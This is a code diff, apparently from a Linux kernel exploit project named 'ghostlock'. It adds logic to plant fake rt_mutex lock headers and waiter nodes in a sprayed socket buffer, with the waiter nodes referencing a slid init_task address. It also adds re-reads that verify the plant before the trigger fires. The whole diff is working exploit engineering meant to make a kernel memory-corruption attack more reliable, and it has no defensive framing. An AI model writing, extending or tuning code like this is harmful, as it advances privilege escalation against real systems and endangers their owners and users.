@@ -406,8 +406,51 @@ namespace ghostlock::route {
              * fresh slot; bounded attempts, then a fail-closed abort - never
              * proceed with a non-zero slot. */
             uintptr_t last_slot = 0;
+            /* pass6.5 (DIAGNOSIS10 §3): the slot window carries the planted
+             * rt_mutex header and must MATCH it (the old zero-window contract
+             * is superseded: the plant is the image the walk consumes). The
+             * active landing delta derives from the heap fields
+             * (fake_w0 = base + delta + W0_OFF); the expected image comes
+             * from the same builder the planter used. */
+            const long long plant_delta =
+                    static_cast<long long>(
+                            session::g_exploit_session.heap.current.fake_w0 -
+                            sbase) -
+                    static_cast<long long>(kernel::W0_OFF);
+            const unsigned char *pbuf =
+                    session::g_exploit_session.heap.skb_buffer.get();
+            const auto plant_index = [sbase](std::uintptr_t slot) {
+                return static_cast<uint32_t>(
+                        ((slot - sbase - attack::kSprayLockAreaBase) /
+                         attack::kSprayLockSlotStride) &
+                        (attack::kSprayLockSlotRotation - 1u));
+            };
+            const auto header_for = [sbase](std::uintptr_t slot,
+                                            unsigned char *out) {
+                const memory::RtMutexHeaderSpec spec{
+                        attack::rt_mutex_node_va(
+                                sbase,
+                                static_cast<uint32_t>(
+                                        ((slot - sbase -
+                                          attack::kSprayLockAreaBase) /
+                                         attack::kSprayLockSlotStride) &
+                                        (attack::kSprayLockSlotRotation - 1u))),
+                        0};
+                (void) memory::build_rt_mutex_header(
+                        {reinterpret_cast<std::byte *>(out),
+                         memory::kRtMutexHeaderBytes},
+                        spec);
+            };
             const auto pick = attack::pick_lock_slot(
-                sbase, [&]() -> uintptr_t { return next_lock_slot(sbase); },
+                [&]() -> uintptr_t { return next_lock_slot(sbase); },
+                [&](std::uintptr_t slot) -> std::size_t {
+                    unsigned char exp[memory::kRtMutexHeaderBytes];
+                    header_for(slot, exp);
+                    return attack::source_window_first_mismatch(
+                            pbuf, kernel::SKB_SEND_SIZE, plant_delta,
+                            slot - sbase, attack::kSprayLockSlotStride,
+                            exp, sizeof exp);
+                },
                 [&last_slot](std::uintptr_t slot, std::size_t bad_off) {
                     last_slot = slot;
                     if (bad_off == attack::kSlotZeroUnknown) {
@@ -420,8 +463,7 @@ namespace ghostlock::route {
                                    bad_off, (size_t) slot);
                     }
                 },
-                session::g_exploit_session.heap.skb_buffer.get(),
-                kernel::SKB_SEND_SIZE, kLockSlotZeroAttempts);
+                kLockSlotZeroAttempts);
             /* pass6.2 (owner addendum item 4): dump the full 4KB source window
              * that maps to the slot region under BOTH landing conventions, so
              * post-run analysis can compare exactly what the kernel should have
@@ -460,6 +502,85 @@ namespace ghostlock::route {
             lockslot = pick.slot;
             pr_info("pselect lock_slot_zerocheck=ok slot=%016zx\n",
                     (size_t) lockslot);
+            /* pass6.5 step 3 (DIAGNOSIS10 §4): post-plant integrity re-read
+             * before the trigger is armed. Re-read the 64 bytes at the lock
+             * and the planted waiter span from the payload image and compare
+             * with what the builder wrote; any mismatch (source-side drift,
+             * later re-stamping, a stale image) aborts the attempt with
+             * PLANT_RECYCLED instead of triggering into garbage. The
+             * kernel-side copies (page recycling, the pselect frame) have no
+             * in-code readback - that blind spot is documented, this closes
+             * the readable half. */
+            {
+                const uintptr_t node_va =
+                        attack::rt_mutex_node_va(sbase, plant_index(lockslot));
+                unsigned char exp_hdr[memory::kRtMutexHeaderBytes];
+                header_for(lockslot, exp_hdr);
+                unsigned char exp_node[memory::kRtMutexWaiterNodeBytes];
+                const memory::RtMutexWaiterSpec node_spec{
+                        node_va, lockslot,
+                        static_cast<uintptr_t>(
+                                ghostlock::profile::slide_init_task()),
+                        static_cast<uint32_t>(kernel::FAKE_WAITER_PRIO)};
+                (void) memory::build_rt_mutex_waiter_node(
+                        {reinterpret_cast<std::byte *>(exp_node),
+                         memory::kRtMutexWaiterNodeBytes},
+                        node_spec);
+                unsigned char exp_legacy[memory::kRtMutexHeaderBytes];
+                const memory::RtMutexHeaderSpec legacy_spec{
+                        session::g_exploit_session.heap.current.fake_w0, 0};
+                (void) memory::build_rt_mutex_header(
+                        {reinterpret_cast<std::byte *>(exp_legacy),
+                         memory::kRtMutexHeaderBytes},
+                        legacy_spec);
+                const std::size_t bad_hdr =
+                        attack::source_window_first_mismatch(
+                                pbuf, kernel::SKB_SEND_SIZE, plant_delta,
+                                lockslot - sbase, 0x40, exp_hdr,
+                                sizeof exp_hdr);
+                const std::size_t bad_node =
+                        attack::source_window_first_mismatch(
+                                pbuf, kernel::SKB_SEND_SIZE, plant_delta,
+                                node_va - sbase, sizeof exp_node, exp_node,
+                                sizeof exp_node);
+                const std::size_t bad_legacy =
+                        attack::source_window_first_mismatch(
+                                pbuf, kernel::SKB_SEND_SIZE, plant_delta,
+                                session::g_exploit_session.heap.current
+                                        .fake_lock -
+                                        sbase,
+                                0x40, exp_legacy, sizeof exp_legacy);
+                if (bad_hdr != attack::kSlotZeroOk) {
+                    pr_warning("PLANT_RECYCLED field=lock_header lock=%016zx "
+                               "off=%zu\n",
+                               (size_t) lockslot, bad_hdr);
+                }
+                if (bad_node != attack::kSlotZeroOk) {
+                    pr_warning("PLANT_RECYCLED field=waiter_node node=%016zx "
+                               "off=%zu\n",
+                               (size_t) node_va, bad_node);
+                }
+                if (bad_legacy != attack::kSlotZeroOk) {
+                    pr_warning("PLANT_RECYCLED field=legacy_header lock=%016zx "
+                               "off=%zu\n",
+                               (size_t) session::g_exploit_session.heap.current
+                                       .fake_lock,
+                               bad_legacy);
+                }
+                if (bad_hdr != attack::kSlotZeroOk ||
+                    bad_node != attack::kSlotZeroOk ||
+                    bad_legacy != attack::kSlotZeroOk) {
+                    pr_warning("pselect deposit_check mode=abort va=%016zx "
+                               "class=sprayed reason=plant-recycled name=lock\n",
+                               (size_t) lockslot);
+                    return -1;
+                }
+                /* the exact 8-byte values the walk will read at the lock */
+                pr_info("STAGE:RTMXHDR plant_page=%016zx root=%016zx "
+                        "leftmost=%016zx owner=0 wait_lock=0 t=%lldus\n",
+                        (size_t) lockslot, (size_t) node_va, (size_t) node_va,
+                        support::trial_now_us());
+            }
             if (lockslot < sbase ||
                 lockslot > sbase + kernel::SKB_SEND_SIZE -
                                    attack::kSprayLockSlotSpan) {
